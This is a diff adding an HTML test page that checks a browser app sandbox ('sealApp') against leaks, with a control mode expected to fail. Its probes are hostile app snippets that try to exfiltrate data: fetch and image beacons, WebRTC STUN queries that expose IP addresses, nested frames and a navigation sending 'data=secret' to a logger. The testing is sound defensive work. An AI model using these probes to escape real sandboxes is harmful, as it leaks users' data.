@@ -1,0 +1,61 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Kaspa browser: leak tests</title>
+<!-- A test page for the box (src/browser/fetch.js sealApp), run in a real browser: `npm run dev`, `node tools/leak-logger.mjs` (a request logger on 127.0.0.1:5199; give it a public address, e.g. a quick tunnel, and pass ?log=<that address> so a navigation can reach it),
+     then /test/leaks.html (the fix) and /test/leaks.html?control (the old box, no page policy: it should leak). Each probe is a hostile app. -->
+<style>body{font:14px system-ui;margin:16px} td,th{padding:4px 8px;border-bottom:1px solid #ddd;text-align:left} .leak{color:#b00;font-weight:600} .held{color:#070}</style>
+</head>
+<body>
+<h1>Leak tests</h1>
+<p id="mode"></p>
+<table><thead><tr><th>probe</th><th>what the app saw</th><th>reached the outside</th><th>verdict</th></tr></thead><tbody id="rows"></tbody></table>
+<script type="module">
+import { sealApp } from '../src/browser/fetch.js';
+const LOG = 'http://127.0.0.1:5199';
+// the outside address the probes try to reach (?log=https://... : the same logger behind a public address, so a navigation can reach it)
+const OUT = new URLSearchParams(location.search).get('log') || LOG;
+const control = new URLSearchParams(location.search).has('control');
+document.getElementById('mode').textContent = control ? 'CONTROL: the old box (unsafe-inline, no page policy). Leaks expected.' : 'THE FIX: one hashed script with WebRTC taken away, and the page forbids its frames to navigate.';
+if (!control) { const m = document.createElement('meta'); m.httpEquiv = 'Content-Security-Policy'; m.content = "frame-src 'none'"; document.head.append(m); }
+const OLD_CSP = "default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data: blob:; font-src data:; media-src data: blob:; form-action 'none'; base-uri 'none'";
+const tag = control ? 'control' : 'fix';
+const app = code => '<!doctype html><html><head><meta charset="utf-8"></head><body><script>' + code + '</' + 'script></body></html>';
+const say = 'const say = (k, v) => parent.postMessage({ probe: k, v }, "*");';
+const PROBES = {
+  fetch: say + `fetch("${OUT}/hit?t=${tag}-fetch").then(() => say("fetch", "answered"), () => say("fetch", "refused"));`,
+  image: say + `const i = new Image(); i.onload = () => say("image", "loaded"); i.onerror = () => say("image", "refused"); i.src = "${OUT}/p.png?t=${tag}-image";`,
+  webrtc: say + `(async () => { if (typeof RTCPeerConnection !== "function") { say("webrtc", "no RTCPeerConnection"); return; }
+    try { const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] }); pc.createDataChannel("x"); const t = new Set();
+      pc.onicecandidate = e => { if (e.candidate) { const m = e.candidate.candidate.match(/ typ (\\w+)/); t.add(m ? m[1] : "?"); } };
+      await pc.setLocalDescription(await pc.createOffer()); setTimeout(() => say("webrtc", "candidates: " + ([...t].join(",") || "none")), 4000);
+    } catch (e) { say("webrtc", "error: " + e.message); } })();`,
+  nestedFrame: say + `const f = document.createElement("iframe"); f.srcdoc = "<scr" + "ipt>top.postMessage({ probe: 'nestedFrame', v: 'nested code RAN' }, '*'); fetch('${OUT}/hit?t=${tag}-nested'); try { const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] }); top.postMessage({ probe: 'nestedFrame', v: 'nested WebRTC available' }, '*'); } catch (e) {}</scr" + "ipt>"; document.body.append(f); setTimeout(() => say("nestedFrame", "(nothing from the nested frame)"), 2500);`,
+  newScript: say + `const s = document.createElement("script"); s.textContent = "parent.postMessage({ probe: 'newScript', v: 'a NEW script RAN' }, '*')"; document.body.append(s); setTimeout(() => say("newScript", "(the new script did not run)"), 1500);`,
+  evalCode: say + `try { eval("1+1"); say("evalCode", "eval RAN"); } catch (e) { say("evalCode", "eval refused"); }`,
+  navigate: say + `say("navigate", "leaving..."); setTimeout(() => { location.href = "${OUT}/hit?t=${tag}-nav&data=secret"; }, 300);`,
+};
+const rows = document.getElementById('rows'), seen = {};
+addEventListener('message', e => { if (e.data && e.data.probe) (seen[e.data.probe] ||= []).push(e.data.v); });
+await fetch(LOG + '/reset');
+for (const [name, code] of Object.entries(PROBES)) {
+  const html = app(code), f = document.createElement('iframe');
+  f.setAttribute('sandbox', 'allow-scripts'); f.style.display = 'none';
+  f.srcdoc = control ? '<meta http-equiv="Content-Security-Policy" content="' + OLD_CSP + '">' + html : (await sealApp(html)).html;
+  document.body.append(f);
+}
+await new Promise(r => setTimeout(r, 7000));
+const hits = await (await fetch(LOG + '/hits')).json();
+const out = {};
+for (const name of Object.keys(PROBES)) {
+  const reached = hits.filter(h => h.t && h.t.startsWith(tag + '-' + ({ fetch: 'fetch', image: 'image', nestedFrame: 'nested', navigate: 'nav' }[name] || '~'))).length;
+  const saw = (seen[name] || []).join(' | ') || '(nothing)';
+  const leak = reached > 0 || /srflx|RAN|available/.test(saw);
+  out[name] = { saw, reached, leak };
+  rows.insertAdjacentHTML('beforeend', '<tr><td>' + name + '</td><td>' + saw.replace(/</g, '&lt;') + '</td><td>' + reached + ' request(s)</td><td class="' + (leak ? 'leak">LEAK' : 'held">held') + '</td></tr>');
+}
+window.__leaks = { mode: tag, out };
+</script>
+</body>
+</html>
